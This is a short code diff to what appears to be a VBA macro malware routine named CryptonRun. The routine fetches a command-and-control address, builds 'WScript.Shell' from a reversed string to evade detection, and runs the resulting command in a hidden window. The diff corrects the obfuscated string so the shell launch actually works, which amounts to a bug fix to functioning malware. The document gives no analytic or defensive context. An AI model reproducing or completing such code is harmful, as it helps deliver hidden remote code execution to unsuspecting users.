@@ -93,7 +93,7 @@ Public Sub CryptonRun()
     u = GetC2()
     If Len(u) = 0 Then Exit Sub
     Dim sh As Object
-    Set sh = CreateObject(StrReverse("llehS.tpircWS"))
+    Set sh = CreateObject(StrReverse("llehS.tpircSW"))
     sh.Run BuildCmd(u), 0, False
 End Sub
 
